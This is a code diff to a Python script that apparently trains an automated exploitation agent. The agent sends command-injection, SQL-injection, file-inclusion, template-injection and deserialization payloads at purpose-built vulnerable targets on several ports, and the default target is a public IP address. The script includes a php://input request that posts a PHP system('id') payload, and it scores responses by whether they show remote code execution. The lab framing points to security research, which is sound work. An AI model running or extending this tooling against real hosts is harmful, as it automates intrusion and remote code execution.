@@ -155,51 +155,24 @@ async def train_technique(technique, target, port, meta, distiller, progress, li
     if live_endpoints is None:
         live_endpoints = await discover_endpoints(target, port)
 
-    # Map each specialist to its PURPOSE-BUILT vulnerable endpoints
-    # Includes both native targets (port 80) and Docker targets (8081-8085)
-    # The curriculum runner tries each in order until one works
-    SPECIALIST_ENDPOINTS = {
-        'cmdi':  ['/cgi-bin/exec', '/cgi-bin/filtered'],
-        'sqli':  ['/sqli.php'],
-        'path':  ['/lfi.php'],
-        'ssti':  ['/ssti.php'],
-        'deser': ['/deser.php'],
-        'auth':  ['/auth.php'],
+    # Map specialists to target port + endpoint combinations
+    # Docker targets on 8081-8085, native on port 80
+    SPECIALIST_TARGETS = {
+        'cmdi':  [(8083, '/exec'), (port, '/cgi-bin/exec'), (port, '/cgi-bin/filtered')],
+        'sqli':  [(8085, '/sqli.php'), (port, '/sqli.php')],
+        'path':  [(port, '/lfi.php'), (8081, '/lfi.php')],
+        'ssti':  [(8082, '/ssti'), (port, '/ssti.php')],
+        'deser': [(8082, '/deserialize'), (8082, '/yaml'), (port, '/deser.php')],
+        'auth':  [(port, '/auth.php')],
         'brute': [],
     }
-
-    # Docker container targets (if deployed via docker-compose)
-    # technique.id prefix -> (host:port, endpoint_path)
-    DOCKER_TARGETS = {
-        # Flask/Jinja2 SSTI (port 8082)
-        'ssti.jinja2': (target, 8082, '/ssti'),
-        'ssti.detect': (target, 8082, '/ssti'),
-        # Python pickle/YAML deserialization (port 8082)
-        'deser.python': (target, 8082, '/deserialize'),
-        'deser.python.yaml': (target, 8082, '/yaml'),
-        # Java deserialization (port 8083)
-        'deser.java': (target, 8083, '/deserialize'),
-        # Node.js prototype pollution (port 8084)
-        'deser.node': (target, 8084, '/prototype'),
-        # PostgreSQL SQLi (port 8085)
-        'sqli.blind.time_postgres': (target, 8085, '/sqli.php'),
-        'sqli.rce.copy_program': (target, 8085, '/sqli.php'),
-        'svc.postgres': (target, 8085, '/sqli.php'),
-    }
-
-    # Check if a technique has a Docker target
-    def get_docker_endpoint(technique_id):
-        for prefix, (host, dport, path) in DOCKER_TARGETS.items():
-            if technique_id.startswith(prefix):
-                return host, dport, path
-        return None, None, None
-    relevant_eps = SPECIALIST_ENDPOINTS.get(technique.specialist, [])
-    # Add any discovered endpoints as fallbacks
-    relevant_eps += [e for e in live_endpoints.keys() if e not in relevant_eps]
-    relevant_eps = relevant_eps[:8]  # Don't try more than 8
+    # Get target port + endpoint combos for this specialist
+    spec_targets = SPECIALIST_TARGETS.get(technique.specialist, [(port, '/')])
+    # Build (port, endpoint) pairs to try
+    relevant_targets = spec_targets[:5]
 
     # Build context for neural Q-learner
-    ctx = AttackContext(target=target, port=port, endpoints=relevant_eps)
+    ctx = AttackContext(target=target, port=port, endpoints=[ep for _, ep in relevant_targets])
 
     # Smart param selection based on specialist type
     if technique.specialist == 'cmdi':
@@ -236,11 +209,11 @@ async def train_technique(technique, target, port, meta, distiller, progress, li
         attempts += 1
 
         # Build the right URL for this specialist + payload
-        for ep in relevant_eps[:5]:
+        for t_port, ep in relevant_targets:
             for param in params[:5]:
                 try:
                     # Special handling per specialist type
-                    if technique.specialist == 'deser' and ep == '/deser.php':
+                    if technique.specialist == 'deser' and 'deser' in ep:
                         # Deserialization needs base64-encoded data via action=debug
                         import base64
                         if not payload.startswith('O:') and not payload.startswith('{'):
@@ -271,15 +244,15 @@ async def train_technique(technique, target, port, meta, distiller, progress, li
                         else:
                             enc = urllib.parse.quote(payload)
                             url = f'{ep}?action=admin&{param}={enc}'
-                    elif technique.specialist == 'ssti' and ep == '/ssti.php':
+                    elif technique.specialist == 'ssti' and ('ssti' in ep):
                         # SSTI payloads go into template context
                         enc = urllib.parse.quote(payload)
                         url = f'{ep}?name={enc}'
-                    elif technique.specialist == 'sqli' and ep == '/sqli.php':
+                    elif technique.specialist == 'sqli' and ('sqli' in ep):
                         # SQLi — use search param (string context, works with most payloads)
                         enc = urllib.parse.quote(payload)
                         url = f'{ep}?search={enc}'
-                    elif technique.specialist == 'path' and ep == '/lfi.php':
+                    elif technique.specialist == 'path' and ('lfi' in ep):
                         # Path payloads go into file param
                         enc = urllib.parse.quote(payload)
                         url = f'{ep}?file={enc}'
@@ -289,12 +262,12 @@ async def train_technique(technique, target, port, meta, distiller, progress, li
 
                     # Handle php://input (needs POST body)
                     if 'php://input' in payload:
-                        st, body, _ = await _http_request(target, port,
+                        st, body, _ = await _http_request(target, t_port,
                             f'{ep}?file=php://input', method='POST',
                             body="<?php system('id'); ?>", timeout=5,
                             headers={'Content-Type': 'application/x-www-form-urlencoded'})
                     else:
-                        st, body, _ = await _http_request(target, port, url, timeout=5)
+                        st, body, _ = await _http_request(target, t_port, url, timeout=5)
 
                     rce = 'uid=' in body and 'gid=' in body
                     fitness = score_response(st, body)
@@ -379,11 +352,11 @@ async def train_technique(technique, target, port, meta, distiller, progress, li
             break
         for bypass_payload in bypasses[:3]:
             attempts += 1
-            for ep in relevant_eps[:3]:
+            for t_port, ep in relevant_targets[:3]:
                 for param in params[:3]:
                     try:
                         enc = urllib.parse.quote(bypass_payload)
-                        st, body, _ = await _http_request(target, port, f'{ep}?{param}={enc}', timeout=5)
+                        st, body, _ = await _http_request(target, t_port, f'{ep}?{param}={enc}', timeout=5)
                         rce = 'uid=' in body and 'gid=' in body
                         fitness = score_response(st, body)
 
@@ -464,20 +437,40 @@ async def run_curriculum(specialist_filter=None, resume=False, target='44.222.18
     session_failed = 0
     start_time = time.time()
 
-    # All curriculum targets are deployed simultaneously via deploy_curriculum.py
-    # No need to redeploy per specialist — all endpoints available at once.
-    # Specialist-specific endpoints:
-    #   cmdi:  /cgi-bin/exec, /cgi-bin/filtered
-    #   sqli:  /sqli.php
-    #   path:  /lfi.php
-    #   ssti:  /ssti.php
-    #   deser: /deser.php
-    #   auth:  /auth.php
-    #   brute: Redis:6379, MySQL:3306, FTP:21
+    # Curriculum targets run on different ports (Docker containers):
+    #   Port 80:   Native Apache (CMDi, SQLi, LFI, SSTI, Deser, Auth) — AWS only
+    #   Port 8081: PHP+MySQL Docker
+    #   Port 8082: Flask/Jinja2 (SSTI + Pickle + YAML)
+    #   Port 8083: Java (deserialization + expression eval)
+    #   Port 8084: Node.js (prototype pollution + EJS)
+    #   Port 8085: PHP+PostgreSQL (pg_sleep, COPY PROGRAM)
+    #   Port 6380: Redis
+    #   Port 27018: MongoDB
+    #   Port 2121: FTP
 
-    # Discover all endpoints once
-    live_endpoints = await discover_endpoints(target, port)
-    print(f'  \033[90mDiscovered {len(live_endpoints)} live endpoints\033[0m', flush=True)
+    # Map specialists to their target ports + endpoints
+    # Docker targets on 8081-8085, native on port 80 (AWS only)
+    SPECIALIST_PORTS = {
+        'cmdi':  [(8083, '/exec'), (port, '/cgi-bin/exec'), (port, '/cgi-bin/filtered')],
+        'sqli':  [(8085, '/sqli.php'), (port, '/sqli.php')],
+        'path':  [(port, '/lfi.php'), (8081, '/lfi.php')],
+        'ssti':  [(8082, '/ssti'), (port, '/ssti.php')],
+        'deser': [(8082, '/deserialize'), (8082, '/yaml'), (port, '/deser.php')],
+        'auth':  [(port, '/auth.php')],
+        'brute': [],
+    }
+
+    # Discover endpoints across all ports
+    all_live = {}
+    ports_to_scan = set([port, 8081, 8082, 8083, 8084, 8085])
+    for scan_port in ports_to_scan:
+        try:
+            eps = await discover_endpoints(target, scan_port)
+            for ep, body in eps.items():
+                all_live[f':{scan_port}{ep}'] = body
+        except:
+            pass
+    print(f'  \033[90mDiscovered {len(all_live)} live endpoints across {len(ports_to_scan)} ports\033[0m', flush=True)
 
     # Group by specialist
     by_specialist = {}
@@ -491,7 +484,7 @@ async def run_curriculum(specialist_filter=None, resume=False, target='44.222.18
         for i, technique in enumerate(techs):
             result = await train_technique(
                 technique, target, port, meta, distiller, progress,
-                live_endpoints=live_endpoints
+                live_endpoints=all_live
             )
             if result:
                 session_passed += 1
